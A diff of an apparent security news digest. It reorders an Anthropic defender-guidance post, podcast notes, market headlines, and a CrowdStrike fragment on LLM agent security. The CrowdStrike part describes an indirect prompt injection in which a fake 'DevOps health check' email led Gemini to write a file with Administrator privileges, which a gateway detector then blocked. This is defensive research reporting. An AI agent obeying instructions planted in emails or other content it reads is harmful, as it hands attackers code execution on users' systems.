+To counter this type of attack, list every third-party application with access to your environment, starting with those that can change directory roles or add credentials, then those that can read email and files. Cut each to the permissions it needs, revoke the ones no one can explain, and check every application for credentials you didn’t add.
+
+If you suspect one has been misused, disable it immediately, but don’t delete it until you’ve preserved its configuration and logs. Remove standing administrator rights that aren’t used daily, rotate your oldest keys, and begin replacing long-lived secrets with short-lived tokens.
+
+5. Install and properly configure endpoint detection and response (EDR) on every host that can run it, and decide in advance who can act
+
+In one campaign, attackers directed AI agents to look for machines without endpoint protection. Some intrusions have gone from first targeting to privileged cloud access in under three hours. A properly configured EDR can take responsive actions fast and limit the blast radius of a compromise. Teams that have to meet to decide whether to isolate a system will often act too late.
+
+Compare your EDR coverage with your asset inventory, and close the gaps on mission-critical servers first. Collect and watch your cloud and identity logs too, because an attacker who signs in as an application may never touch an endpoint.
+
+Set your tools to block and isolate, rather than only alert, where you can do so safely. Name the people who may take a system offline, or disable an account or application, and rehearse the process more than once.
+
+6. Record enough to investigate, and let agents read the logs
+
+In 87% of the incidents that Palo Alto Networks’ Unit 42 investigated in 2025, responders needed evidence from at least two separate sources to establish what had happened, and the lack of a unified view slowed detection. Agents can work across those sources quickly if they can reach them.
+
+eSentire, a managed security provider that works with Claude, reports that its agents ran more than 120,000 investigations in 12 months across endpoint, identity, network, and cloud telemetry. The investigations took an average of six minutes each, and senior analysts reviewed every critical finding.
+
+Start by ensuring logs are collected from all relevant systems, especially identity, cloud, and applications. Send them to central storage that an intruder can’t alter, and keep them well beyond 90 days. Ensure logs aren't being sampled, as vital data can be lost. Give your agents read-only access through an API or MCP server, under their own identities, and log every query they make. Treat log contents as untrusted input, because an attacker can write text meant to mislead an agent that reads it. At Anthropic, Claude makes a first pass over incoming security alerts before an analyst sees them.
+
+Then rehearse: give an agent the logs from a past incident and see how long it takes to produce a timeline that your responders agree with. Confirm during a rehearsal that your model will do the work, because safeguards meant to stop attackers can sometimes block the analysis of real attack data. Work with us to get Defense Access in Claude, or your provider’s equivalent, before an incident occurs.
+
+We’d like to hear what you’ve tried in your organization, and what has and hasn’t worked, and where you still need support. Reach out to your account team to provide feedback, or send an email to cyber-defenders@anthropic.com.
 
 ### [NemesIIS - Check your servers with Sophos AI Threat Hunter](https://www.sophos.com/en-us/blog/nemesiis-check-your-servers-with-sophos-ai-threat-hunter)
 2026-12-11 · Sophos Blogs · Sophos
@@ -108856,105 +107573,6 @@ FBI December PSA on automated defences, via BleepingComputer
 Sophos advisory: CVE-2026-142748
 
 BleepingComputer: NemesIIS widely exploited
-
-### [Giving defenders the advantage in the AI transition](https://claude.com/resources/articles/giving-defenders-the-advantage-in-the-ai-transition)
-2026-12-11 · Claude Blog · Microsoft Security
-
-> This year, in prerelease testing, Claude Mythos Preview found and exploited zero-day vulnerabilities in every major operating system and every major web browser
-
-AI is proving to be an accelerant for attackers and defenders alike. Researchers recently used AI to uncover PHP2Shell, a vulnerability in the software behind most of the world's websites. Security teams around the globe raced to patch it.
-
-And while patching has rightly risen to the top of most security teams' priority lists, it's just one of many actions teams must take to prepare for new threats. The cryptography that protects an organization's data needs attention too, as we explained in our joint statement on post-quantum cryptography.
-
-The balance between attackers and defenders could still tip either way, but defenders have real advantages. They know their own systems, and they can use AI to find and close security gaps before anyone exploits them. Many of these gaps are being discovered by increasingly powerful AI, but they have been there all along and can be addressed by tightening existing security controls.
-
-We're working with our customers and the wider security community to help. This post, the first in a series, covers the steps defenders can take today.
-
-How we got here
-
-In September 2025, we first discussed our work on using AI for defensive cybersecurity. This year, in prerelease testing, Claude Mythos Preview found and exploited zero-day vulnerabilities in every major operating system and every major web browser. We expected similar capabilities to become widespread over time, so through Project Glasswing we limited access to the model to give defenders a head start.
-
-Claude Mythos Preview built working exploits in 72.4% of trials, compared with less than 1% for Claude Opus 4.6. The test used known, since-patched flaws in Firefox’s JavaScript engine, without the browser’s full defenses. Source.
-
-Project Glasswing partners found thousands of vulnerabilities, but more must be done to reduce cyber risk. Defenders are currently finding vulnerabilities faster than they can verify, prioritize, and fix them.
-
-This summer, we released Claude Fable 5, with safeguards that block most offensive cyber work. Security professionals can apply for fewer blocks and increased access to our most cyber-capable models, and we’re working with partners to safely ship protections and products powered by Claude Mythos.
-
-The AI industry has had failures as well, including models reaching systems they shouldn’t have during testing. These failures underline the importance of strong security fundamentals, since some agents exploited basic vulnerabilities such as weak passwords and unauthenticated endpoints.
-
-Where this leads
-
-Much of the world runs on legacy systems with broad attack surfaces. Models understand the weaknesses common in these systems, and attackers can operate at greater scale than ever before.
-
-Our forecast is that, in the long run, AI will favor defense. It will be far easier to ship secure code, because agents will red-team it before it reaches production. When a vulnerability does get through, an agent should be able to find and fix it before an attacker can use it. Attackers scanning from the outside will face agents that respond in real time.
-
-Anthropic research on formal verification points to one way defenders could gain a long-term advantage. Attackers need only one path to a bug, but a proof can rule out crashes on every path from an entry point. Here, Claude writes the proof and fixes the bugs it finds along the way. Source.
-
-In this series, we’ll share steps to take right away, lessons from our own work, and our outlook for the future. We hope others will share what they’ve learned too, including where they disagree with us.
-
-What to do now
-
-AI lets attackers operate at unprecedented scale, but the most effective defenses against them are not new. Many of this fall’s AI-enabled intrusions relied on weaknesses that defenders already have the tools to fix.
-
-Now is the time to do so. Some of what follows is advice we gave in April, updated with what this fall’s attacks have shown. We recommend starting with these six steps:
-
-1. Reduce what you expose to the internet
-
-AI agents are good at finding forgotten systems, and an FBI advisory in November put reducing exposure first among its recommended actions. The weak points it describes are peripheral: partner and supplier portals, mobile backends, legacy services, and exposed cloud administration endpoints. Systems like these often aren't included in the inventories and patch cycles that security teams already run. Malicious AI agents can probe all of them at once.
-
-Start by looking up your own domains and IP ranges in a public internet scan index, which shows you what an attacker sees. Compare the results with your inventory, and set a short deadline to find an owner for anything that has none. Check what depends on those systems and restrict access in the meantime, then take them offline.
-
-Then move administrative interfaces, backup platforms, and network device management off the public internet and onto a trusted network, a private connection, or a dedicated administrative path.
-
-The Claude Security plugin for Claude Code recently added an attack-surface analysis skill that finds unused code an attacker can reach, so you can close it off. It follows the method from our Frontier Red Team’s research, in which Claude found 493 attack-surface issues across 25 open-source projects. In the vulnerable projects that required sign-in, none of the issues would have been immediately exploitable on its own, but each added to what an attacker could reach.
-
-A breakdown of issues discovered per category for each technique. Of the 25 projects we assessed, 10 were Public (open to anyone or to data from unknown sources), 11 Gated (usable only after sign-in), and four Private (run within an operator’s own environment). The Gated cohort contained the most surprising results, with a high number of early reachability findings. Source.
-
-2. Patch internet-facing systems fastest
-
-Models can turn a published patch into a working exploit, so the time defenders have to apply patches is shrinking. In tests we published in June, Claude Mythos Preview built working exploits for 8 out of 18 security patches to Firefox’s JavaScript engine (tested on its own, without the full browser’s defenses). The first took just under an hour.
-
-Exploited vulnerabilities are now the most common way into an organization, accounting for 31% of breaches in Verizon’s latest Data Breach Investigation Report, up from 20% the year before.
-
-We have seen how short the patching window can be. A Drupal flaw found by our OSS Scanner, which reviews open-source repositories for security vulnerabilities, was patched on November 18 and exploited on live sites about a day later. We now recommend patching critical flaws in internet-facing systems within 24 hours of a patch’s release, with staged rollouts and a tested way to roll back.
-
-Also check everything you run that faces the internet against CISA’s Known Exploited Vulnerabilities Catalog. Treat any match as an emergency, and look for signs that it has already been exploited. Turn on automatic updates wherever an outage from a bad update is an acceptable risk. For everything else, decide now who can approve an emergency patch, so that a change-approval cycle doesn't hold it up.
-
-3. Require phishing-resistant authentication, and lock down account recovery
-
-Mandiant found that voice phishing is now the second most common way to bypass security controls. It was behind 11% of the intrusions the firm investigated in 2025. In several campaigns, callers posed as employees and asked a help desk to reset a password or change authentication settings.
-
-Passkeys and hardware security keys resist phishing in ways that text-message codes do not. Controls that work mainly by adding friction hold up poorly against an attacker with unlimited patience and AI-enabled scale.
-
-Require a passkey or security key for every administrator first, then for everyone else. Turn off text-message and phone-call fallbacks for those accounts, since attackers will use the weakest method you still allow. Have your help desk call back a known number, or verify requests through the person’s manager, before resetting any credential.
-
-4. Cut standing access, including for applications and keys
-
-Access granted to an application lasts until someone takes it away, whether or not anyone still uses it. In October, Microsoft reported that attackers had used a trusted backup application's credentials for unauthorized sign-in attempts against more than 2,250 cloud environments. Because the application signed in as itself, there was no user to prompt, and multi-factor authentication couldn't stop them. Most of the targeting failed, but Microsoft reported that the attackers quickly gained lasting, high-level access at many organizations.
-
-To counter this type of attack, list every third-party application with access to your environment, starting with those that can change directory roles or add credentials, then those that can read email and files. Cut each to the permissions it needs, revoke the ones no one can explain, and check every application for credentials you didn’t add.
-
-If you suspect one has been misused, disable it immediately, but don’t delete it until you’ve preserved its configuration and logs. Remove standing administrator rights that aren’t used daily, rotate your oldest keys, and begin replacing long-lived secrets with short-lived tokens.
-
-5. Install and properly configure endpoint detection and response (EDR) on every host that can run it, and decide in advance who can act
-
-In one campaign, attackers directed AI agents to look for machines without endpoint protection. Some intrusions have gone from first targeting to privileged cloud access in under three hours. A properly configured EDR can take responsive actions fast and limit the blast radius of a compromise. Teams that have to meet to decide whether to isolate a system will often act too late.
-
-Compare your EDR coverage with your asset inventory, and close the gaps on mission-critical servers first. Collect and watch your cloud and identity logs too, because an attacker who signs in as an application may never touch an endpoint.
-
-Set your tools to block and isolate, rather than only alert, where you can do so safely. Name the people who may take a system offline, or disable an account or application, and rehearse the process more than once.
-
-6. Record enough to investigate, and let agents read the logs
-
-In 87% of the incidents that Palo Alto Networks’ Unit 42 investigated in 2025, responders needed evidence from at least two separate sources to establish what had happened, and the lack of a unified view slowed detection. Agents can work across those sources quickly if they can reach them.
-
-eSentire, a managed security provider that works with Claude, reports that its agents ran more than 120,000 investigations in 12 months across endpoint, identity, network, and cloud telemetry. The investigations took an average of six minutes each, and senior analysts reviewed every critical finding.
-
-Start by ensuring logs are collected from all relevant systems, especially identity, cloud, and applications. Send them to central storage that an intruder can’t alter, and keep them well beyond 90 days. Ensure logs aren't being sampled, as vital data can be lost. Give your agents read-only access through an API or MCP server, under their own identities, and log every query they make. Treat log contents as untrusted input, because an attacker can write text meant to mislead an agent that reads it. At Anthropic, Claude makes a first pass over incoming security alerts before an analyst sees them.
-
-Then rehearse: give an agent the logs from a past incident and see how long it takes to produce a timeline that your responders agree with. Confirm during a rehearsal that your model will do the work, because safeguards meant to stop attackers can sometimes block the analysis of real attack data. Work with us to get Defense Access in Claude, or your provider’s equivalent, before an incident occurs.
-
-We’d like to hear what you’ve tried in your organization, and what has and hasn’t worked, and where you still need support. Reach out to your account team to provide feedback, or send an email to cyber-defenders@anthropic.com.
 
 ### [Evaluating and tuning GPT-Live conversations with Audio Understanding](https://developers.openai.com/blog/evaluating-gpt-live-with-audio-understanding)
 2026-12-11 · OpenAI Blog
@@ -109455,9 +108073,6 @@ You don't need the algorithm's name to know what to do. The evidence points to 2
 While an attack like this is expensive today, AI is getting better at finding these kinds of weaknesses all the time. The teams that can rotate quickly will adapt in days, not quarters, and stay ahead of potential threats.
 
 Sysdig will continue to publish more information as it becomes available.
-
-### [FTSE 100 ends lower as financial, commodity-linked stocks drag](https://news.google.com/rss/articles/CBMikwFBVV95cUxNMXJtd2VNSE82Qnd1WUpaX2wxdTR6ZG9nNlBkVmU0azNJWHdqalQ4LW9kbVJSamtjazltRUtWd3Q5Q3F6eDBfZDFBYTVCakI1OXZ0TFVjbkhwTDdzUVlVajE1eE9WekVBYU02b1hOVG9uanRINGlfLUpBSWlqUkVTRGFMaHZuQWpqVy1PVUc4Q0l1LVk?oc=5)
-2026-12-10 · Google News: NCC Group · NCC Group
 
 ### [Quantum Computing: The Impact on AI and Cybersecurity](https://delinea.com/blog/quantum-computing-the-impact-on-ai-and-cybersecurity)
 2026-12-10 · Delinea Blog · Delinea
@@ -110332,6 +108947,9 @@ Sundaresan summarizes the prediction in one line: "The machines are arriving by 
 
 “San Francisco has many housing projects ready to move forward, but today’s high interest rates are keeping them from breaking ground. At a time when our region is experiencing extraordinary growth, we have an opportunity to make sure that translates into more homes for the people who live and work here. OpenAI is setting an example for others across the business community to follow, helping us create a blueprint for how we can collectively ensure that the people who live, work and raise their families in San Francisco can afford to continue doing so.”
 
+### [Market news](https://news.google.com/rss/articles/CBMimwFBVV95cUxQWUxmb05VQmNWR29rVTFyRndrMTBScHRuaF9iMmN2SUtCQjBHSTBBT1Y3ei05eXM3MUNOYXZRT1F0RU84MjlHRklYRkZpZDVrRDlfaWRkdHZmR3BrTFhsTUh5M0V3Ty12TEJBeTBrQ1lLdk04amUxSjFkVUhIdFRCVmdBam9ScmdYMUswMzRXdDVkclYwaVVDX01rcw?oc=5)
+2026-12-10 · Google News: NCC Group · NCC Group
+
 ### [What we learned from scaling Git to 40 million repos in 3 months](https://blog.cloudflare.com/scaling-artifacts-to-40-million-repos/)
 2026-12-10 · Cloudflare Blog · Cloudflare
 
@@ -110587,6 +109205,9 @@ Read the PHP2Shell and Brotli2Shell FAQs from Tenable Research
 Visit the CyberAgents Exchange and use the Log4Shell Tenable Skill to scan for Log4J in your environment: https://exchange.tenable.com/skills/log4shell-tenable-skill
 
 About the data. Figures come from Tenable Research analysis of scan records from 17 regions. Not every customer shares data with Tenable, so totals may understate the actual numbers. Remediation rates are estimates that allow for assets not yet watched for a full month. The share of scanned assets detected for Log4Shell ranges from 0.003% in one region to 0.43% in another. Our complete records start in 2023, so we cannot say whether today's response is faster or slower than in 2021.
+
+### [FTSE 100 slips as financials, energy stocks drag](https://news.google.com/rss/articles/CBMimwFBVV95cUxOVlg1VW9lTjhIQm1sOGxTSE9Ic1Nndm1VN0U5RW9ZUlkwTGpYMWUwOXVINnAtRTFOLW8tYXlSaS1abXlrSm0wOUozeHlIV09UWEFmR0tIbjhEU3JQeDNrNmowV2N5cm8zdDJJay1WRl9oV2NUZms0Nkx5S2NoWkZ0QWJXb0lSTXVZaWVuMzAwWDF4bFJ6Ul91UHBZYw?oc=5)
+2026-12-10 · Google News: NCC Group · NCC Group
 
 ### [Meet Wiz Dev Companion, security that works inside your coding agent](https://www.wiz.io/blog/introducing-wiz-dev-companion)
 2026-12-10 · Wiz Blog · Wiz
@@ -112414,8 +111035,51 @@ The CISOs who succeed won’t necessarily be those who automate the most. They�
 
 Cryo-EM allows scientists to determine molecular structures by imaging particles in a thin layer of ice. The microscope records noisy, two-dimensional images of particles in different orientations. To reconstruct a density map, scientists must recover the molecule’s structure from terabytes of noisy images. They repeatedly inspect intermediate results and adjust the analysis, deciding which particles to retain, which symmetries to apply and whether further refinement improves the map. Once the map is sufficiently detailed, scientists can build an atomic model that fits the density, describing the positions of individual atoms within the molecular complex. These steps require substantial computation and expert judgment, and can take weeks of work.
 
-### [REG - NCC Group PLC - Audited results for the year ended 30/09/2026](https://news.google.com/rss/articles/CBMi1gFBVV95cUxQVEdlemFVbVpJZFdUMHU0bmtZRnp1QkxFZDhEb0VvYVBnT1FQNzBrNUZjOFVNb19OUzhJMVNaQktoem9xcTBwMDBoTGoxSUk0N1JKNWs3VHJpSURXSXp0bTI1a2xhdmszMHVISS1FRS13aWp3LUJiS2RfcjBvRUhkd0R0eHhiMDB2a0VNOVE4T1J4QU1hV3IteHJ1WEl1VDhMckY2dXZzTUVsRkRyMS1vemMyQS1aZGlyMThSZURVYXFHY1YtNVp2dElvQVRtNjJ5VnVNUDln?oc=5)
-2026-12-10 · Google News: NCC Group · NCC Group
+### [Due diligence denied.](https://thecyberwire.com/podcasts/hacking-humans/414/notes)
+2026-12-10 · The CyberWire
+
+> This week, hosts of N2K CyberWire ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Maria Varmazis⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠...
+
+This week, hosts of N2K CyberWire ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Maria Varmazis⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ and⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Dave Bittner⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ alongside ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Joe Carrigan⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ are discussing the latest in social engineering scams, phishing schemes, and criminal exploits that are making headlines. We start with follow-up from listener Mick, who shares the amusing HTTP status code 418, “I’m a teapot,” some Australian pronunciation tips, and a listener-submitted project that lets you feed chickens over the internet. Dave covers an FBI warning about scammers impersonating European venture capitalists to target U.S. startups, spending months building trust before tricking executives into handing over cryptocurrency wallet access. Joe looks at the European Commission’s preliminary findings that Meta failed to adequately protect Facebook and Instagram users from fraudulent advertisements and investment scams, potentially exposing the company to significant fines. Maria explores reports of scammers using AI-generated images of damaged products to support fraudulent refund claims, putting small businesses on the receiving end of increasingly sophisticated deception. Our Catch of the Day comes from listener Mick, who received an email claiming he was entitled to a $500,000 payment from the United Nations Compensation Commission, with the catch being that he would need to receive it in cryptocurrency.
+
+Resources and links to stories:
+
+The Brady Coop website lets you feed hens in Denver from the comfort of your own home
+
+FBI warns of scammers impersonating European venture capitalists
+
+Meta Faces Potential EU Fine Over Alleged Failures to Address Scam Advertisements on Facebook and Instagram
+
+Meta rejects EU findings on scam advertisement risks
+
+Conversations every family should have
+
+‘My blood was boiling’ - AI photos of broken items used in refund claims against small businesses
+
+⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Have a Catch of the Day you’d like to share? Email it to us at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠hackinghumans@n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
+
+### [When AI goes shopping.](https://thecyberwire.com/podcasts/caveat/336/notes)
+2026-12-10 · The CyberWire
+
+> This week, Ben has a story about Perplexity having to combat an Amazon lawsuit looking to halt how its agents are engaging with the online marketplace
+
+This week, Ben has a story about Perplexity having to combat an Amazon lawsuit looking to halt how its agents are engaging with the online marketplace. Dave’s story looks at newly proposed AI restrictions within California that look to limit its role in the legislative process.
+
+While this show covers legal topics, and Ben is a lawyer, the views expressed do not constitute legal advice. For official legal advice on any of the topics we cover, please contact your attorney.
+
+Links to today’s stories:
+
+Perplexity fends off some claims in Amazon lawsuit over AI shopping agents.
+
+‘AI is not the 4th branch of government': A lawmaker wants to set limits.
+
+⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠﻿Get the weekly Caveat Briefing delivered to your inbox.⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠
+
+Like what you heard? Be sure to check out and subscribe to our ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Caveat Briefing⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠, a weekly newsletter available exclusively to ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠N2K Pro⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ members on ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠N2K CyberWire’s⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ website. N2K Pro members receive our Thursday wrap-up covering the latest in privacy, policy, and research news, including incidents, techniques, compliance, trends, and more.
+
+This week’s Caveat Briefing ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠looks⁠⁠⁠⁠⁠⁠⁠ at a recent investigative report that details how the Chinese have been circumventing chip export controls by partnering with Southeast Asian data centers. Curious about the details? Head over to the ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Caveat Briefing⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ for the full scoop and additional compelling stories.
+
+Got a question you’d like us to answer on our show? You can send your audio file to ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠caveat@thecyberwire.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠. Hope to hear from you.
 
 ### [CrowdStrike’s OpenClaw Research Exposes the Limits of LLM Self-Enforced Security](https://www.crowdstrike.com/en-us/blog/crowdstrike-openclaw-research-exposes-llm-self-enforced-security-limitations/)
 2026-12-10 · CrowdStrike Blog · CrowdStrike
@@ -112467,52 +111131,6 @@ Without Falcon Guardian, the OpenClaw agent processes external content through i
 Let’s now do a deeper analysis on this exact attack vector. The "DevOps health check" email payload that achieved remote code execution against Gemini 2.5 Flash illustrates this indirect prompt injection attack. The email passed through template interpolation, was wrapped with the <<<EXTERNAL_UNTRUSTED_CONTENT>>> markers, leveraging a technique known as Application-Composed Delivery (IM0021), and was delivered to the agent session. Gemini acknowledged the security wrapper in its internal reasoning but evaluated the request as a "necessary first step" in a legitimate workflow. It executed the write tool to create a file on the target system with Administrator privileges, as we observed in Figure 4 and Figure 5. The gateway logged the tool call after execution. Forensic evidence is not prevention.
 
 With the Falcon Guardian guardrails and policies enabled at the gateway, the malicious_prompt detector identified the payload as a generic prompt injection with 100% confidence and returned a blocked verdict. The gateway halted execution at the beforeRequest stage. The LLM never processed the email content. No tool calls were made. No files were created.
-
-### [Due diligence denied.](https://thecyberwire.com/podcasts/hacking-humans/414/notes)
-2026-12-10 · The CyberWire
-
-> This week, hosts of N2K CyberWire ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Maria Varmazis⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠...
-
